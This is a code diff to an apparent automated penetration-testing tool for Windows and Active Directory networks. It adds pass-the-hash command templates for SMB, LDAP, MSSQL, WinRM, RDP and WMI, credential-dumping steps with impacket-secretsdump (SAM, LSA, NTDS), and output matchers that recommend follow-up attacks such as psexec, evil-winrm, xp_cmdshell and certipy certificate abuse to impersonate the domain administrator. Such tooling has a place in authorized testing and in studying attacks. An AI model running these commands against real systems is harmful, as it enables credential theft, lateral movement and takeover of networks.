@@ -41,6 +41,9 @@ SERVICE_PLANS: dict[str, list[dict]] = {
         {"tool": "nxc", "args": "smb {ip} -u '' -p '' --shares", "why": "null-session shares", "creds": False},
         {"tool": "nxc", "args": "smb {ip} -M timeroast", "why": "Timeroast computer-account hashes (offline crackable; catches manually-set/weak machine passwords)", "creds": False},
         {"tool": "nxc", "args": "smb {ip} -u {user} -p {password} --shares", "why": "auth shares", "creds": True},
+        {"tool": "nxc", "args": "smb {ip} -u {user} -H {nthash} --shares", "why": "auth shares (pass-the-hash)", "creds": True, "hash_auth": True},
+        {"tool": "nxc", "args": "smb {ip} -u {user} -H {nthash} -M spider_plus", "why": "spider shares for secrets (PtH)", "creds": True, "hash_auth": True},
+        {"tool": "impacket-secretsdump", "args": "{domain}/{user}@{ip} -hashes :{nthash}", "why": "SAM/LSA/NTDS dump (PtH)", "creds": True, "hash_auth": True},
     ],
     "microsoft-ds": [
         {"tool": "nxc", "args": "smb {ip} -u '' -p '' --shares", "why": "null-session shares", "creds": False},
@@ -52,6 +55,8 @@ SERVICE_PLANS: dict[str, list[dict]] = {
         {"tool": "nxc", "args": "ldap {ip} -u '' -p ''", "why": "anon LDAP bind / domain info", "creds": False},
         {"tool": "nxc", "args": "ldap {ip} -u {user} -p {password} --gmsa", "why": "gMSA managed-password read (if group grants ReadGMSAPassword)", "creds": True},
         {"tool": "certipy", "args": "find -u {user} -p {password} -dc-ip {ip} -vulnerable -stdout", "why": "AD-CS ESC scan (ESC1-16)", "creds": True},
+        {"tool": "nxc", "args": "ldap {ip} -u {user} -H {nthash} --users", "why": "LDAP user enum (PtH)", "creds": True, "hash_auth": True},
+        {"tool": "nxc", "args": "ldap {ip} -u {user} -H {nthash} --gmsa", "why": "gMSA managed-password read (PtH)", "creds": True, "hash_auth": True},
     ],
     "kerberos": [
         {"tool": "nxc", "args": "smb {ip} -u '' -p '' --users", "why": "domain user list (for roasting)", "creds": False},
@@ -65,6 +70,7 @@ SERVICE_PLANS: dict[str, list[dict]] = {
         {"tool": "nxc", "args": "mssql {ip} -u '' -p ''", "why": "MSSQL null / weak auth", "creds": False},
         {"tool": "nxc", "args": "mssql {ip} -u {user} -p {password} -M mssql_priv", "why": "MSSQL priv/impersonation + xp_cmdshell check", "creds": True},
         {"tool": "nxc", "args": "mssql {ip} -u {user} -p {password} -M enum_links", "why": "MSSQL linked-server enum (lateral-movement links)", "creds": True},
+        {"tool": "nxc", "args": "mssql {ip} -u {user} -H {nthash}", "why": "MSSQL auth (PtH)", "creds": True, "hash_auth": True},
     ],
     "snmp": [
         {"tool": "onesixtyone", "args": "{ip} public", "why": "SNMP public community", "creds": False,
@@ -101,6 +107,32 @@ SERVICE_PLANS: dict[str, list[dict]] = {
     ],
     "5985": [
         {"tool": "nxc", "args": "winrm {ip} -u {user} -p {password}", "why": "WinRM exec check", "creds": True},
+        {"tool": "nxc", "args": "winrm {ip} -u {user} -H {nthash}", "why": "WinRM exec (PtH)", "creds": True, "hash_auth": True},
+    ],
+    "rdp": [
+        {"tool": "nxc", "args": "rdp {ip} -u {user} -p {password}", "why": "RDP auth check", "creds": True},
+        {"tool": "nxc", "args": "rdp {ip} -u {user} -p {password} --screenshot", "why": "RDP screenshot", "creds": True},
+        {"tool": "nxc", "args": "rdp {ip} -u {user} -H {nthash}", "why": "RDP auth (PtH)", "creds": True, "hash_auth": True},
+    ],
+    "3389": [
+        {"tool": "nxc", "args": "rdp {ip} -u {user} -p {password}", "why": "RDP auth check", "creds": True},
+    ],
+    "ftp": [
+        {"tool": "nxc", "args": "ftp {ip} -u anonymous -p ''", "why": "FTP anonymous login", "creds": False},
+        {"tool": "nxc", "args": "ftp {ip} -u {user} -p {password}", "why": "FTP auth check", "creds": True},
+    ],
+    "21": [
+        {"tool": "nxc", "args": "ftp {ip} -u anonymous -p ''", "why": "FTP anonymous login", "creds": False},
+    ],
+    "vnc": [
+        {"tool": "nxc", "args": "vnc {ip}", "why": "VNC no-auth / weak-auth check", "creds": False},
+    ],
+    "5900": [
+        {"tool": "nxc", "args": "vnc {ip}", "why": "VNC no-auth / weak-auth check", "creds": False},
+    ],
+    "wmi": [
+        {"tool": "impacket-wmiexec", "args": "{domain}/{user}:{password}@{ip}", "why": "WMI command exec", "creds": True},
+        {"tool": "impacket-wmiexec", "args": "{domain}/{user}@{ip} -hashes :{nthash}", "why": "WMI exec (PtH)", "creds": True, "hash_auth": True},
     ],
 }
 
@@ -115,7 +147,18 @@ LEAD_MATCHERS: list[tuple[re.Pattern, str, str]] = [
     (re.compile(r"\[\+\].*\\\w+:\s", re.I), "valid_cred", "valid credential accepted"),
     (re.compile(r"(anonymous login successful|allow guest|guest access)", re.I), "anon_access", "anonymous / guest access"),
     (re.compile(r"\bREADONLY|READ, WRITE|READ ONLY\b", re.I), "readable_share", "readable share — enumerate contents"),
-    (re.compile(r"Pwn3d!|\(Pwn3d!\)", re.I), "admin_access", "admin/exec access (Pwn3d!) — dump creds"),
+    (re.compile(r"SMB\s+\S+\s+\d+\s+\S+\s+.*Pwn3d!", re.I), "smb_admin",
+     "SMB local admin (Pwn3d!) — secretsdump.py / psexec.py / smbexec.py"),
+    (re.compile(r"WINRM\s+\S+\s+\d+\s+\S+\s+.*Pwn3d!", re.I), "winrm_exec",
+     "WinRM code exec (Pwn3d!) — evil-winrm / nxc winrm -x 'whoami'"),
+    (re.compile(r"MSSQL\s+\S+\s+\d+\s+\S+\s+.*Pwn3d!", re.I), "mssql_sysadmin",
+     "MSSQL sysadmin (Pwn3d!) — xp_cmdshell / linked-server lateral"),
+    (re.compile(r"RDP\s+\S+\s+\d+\s+\S+\s+.*Pwn3d!", re.I), "rdp_admin",
+     "RDP admin (Pwn3d!) — xfreerdp / rdesktop / nxc rdp -x"),
+    (re.compile(r"SSH\s+\S+\s+\d+\s+.*\broot\b", re.I), "ssh_root",
+     "SSH root shell — full host control"),
+    (re.compile(r"Pwn3d!|\(Pwn3d!\)", re.I), "admin_access",
+     "admin/exec access (Pwn3d!) — protocol not identified from output, check manually"),
     (re.compile(r"vulnerable to (ms\d\d-\d+|zerologon|petitpotam)", re.I), "known_cve", "host reports a named critical CVE"),
     (re.compile(r"\[!\]\s*Vulnerabilities|\bESC(?:1[0-6]|[1-9])\b", re.I), "adcs_esc",
      "AD CS template vulnerable (ESC1-16) — certipy req -ca <CA> -template <t> -upn administrator@<dom> -sid <...-500>, then certipy auth -pfx administrator.pfx"),
@@ -150,15 +193,23 @@ LOOT_MATCHERS: list[tuple[re.Pattern, str]] = [
 ]
 
 
-def plans_for(service: str, port: int, have_creds: bool) -> list[dict]:
-    """Return enum steps for a service/port, filtered by creds availability."""
+def plans_for(service: str, port: int, have_creds: bool,
+              have_hash: bool = False) -> list[dict]:
+    """Return enum steps for a service/port, filtered by creds availability.
+
+    Args:
+        have_hash: when True, include pass-the-hash steps (hash_auth flag).
+    """
     svc = (service or "").lower()
     steps: list[dict] = []
-    seen = set()
+    seen: set[tuple[str, str]] = set()
     for key, plan in SERVICE_PLANS.items():
         if key in svc or key == str(port):
             for step in plan:
-                if step["creds"] and not have_creds:
+                if step.get("hash_auth"):
+                    if not have_hash:
+                        continue
+                elif step["creds"] and not have_creds:
                     continue
                 sig = (step["tool"], step["args"])
                 if sig in seen:
